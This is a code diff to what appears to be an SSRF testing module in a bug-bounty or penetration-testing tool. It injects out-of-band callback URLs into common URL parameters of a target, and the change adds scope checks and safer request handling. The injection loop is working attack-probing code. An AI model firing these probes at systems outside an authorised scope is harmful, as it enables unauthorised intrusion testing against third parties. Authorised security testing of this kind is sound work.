@@ -27,7 +27,10 @@ import urllib.request
 import urllib.error
 from typing import Any, Callable, Dict, List
 
-from .base import AttackResult, _result_error
+from .base import (
+    AttackResult, _result_error, check_target_scope,
+    merge_program_headers, safe_urlopen, scoped_program,
+)
 
 
 _DEFAULT_PARAMS = ("url", "next", "redirect", "image", "callback",
@@ -49,29 +52,35 @@ def run(target: str, opts: Dict[str, Any]) -> AttackResult:
     if not oob_host:
         return _result_error("ssrf",
             "interactsh_url not configured (settings.json:interactsh_url)")
+    program = opts.get("program")
+    scope_err = check_target_scope(target, program)
+    if scope_err:
+        return _result_error("ssrf", scope_err)
     params  = opts.get("candidate_params") or list(_DEFAULT_PARAMS)
     method  = opts.get("method", "GET")
+    headers = merge_program_headers(opts.get("headers"), program)
     observe = opts.get("oob_observed")  # optional callable
 
     sent: List[Dict[str, Any]] = []
-    for param in params:
-        # Unique per-param token so the OOB log lets us trace which
-        # parameter triggered the request.
-        token   = secrets.token_hex(6)
-        payload = f"http://{token}.{oob_host}/"
-        url     = _inject(target, param, payload)
-        try:
-            req = urllib.request.Request(url, method=method)
-            with urllib.request.urlopen(req, timeout=8) as resp:
-                status = resp.status
-        except urllib.error.HTTPError as e:
-            status = e.code
-        except Exception as e:
+    with scoped_program(program):
+        for param in params:
+            # Unique per-param token so the OOB log lets us trace which
+            # parameter triggered the request.
+            token   = secrets.token_hex(6)
+            payload = f"http://{token}.{oob_host}/"
+            url     = _inject(target, param, payload)
+            try:
+                req = urllib.request.Request(url, method=method, headers=headers)
+                with safe_urlopen(req, timeout=8) as resp:
+                    status = resp.status
+            except urllib.error.HTTPError as e:
+                status = e.code
+            except Exception as e:
+                sent.append({"param": param, "payload": payload, "url": url,
+                             "error": str(e)})
+                continue
             sent.append({"param": param, "payload": payload, "url": url,
-                         "error": str(e)})
-            continue
-        sent.append({"param": param, "payload": payload, "url": url,
-                     "status": status, "token": token})
+                         "status": status, "token": token})
 
     # Without OOB polling we can't confirm the callback. Defer to caller.
     observed = False
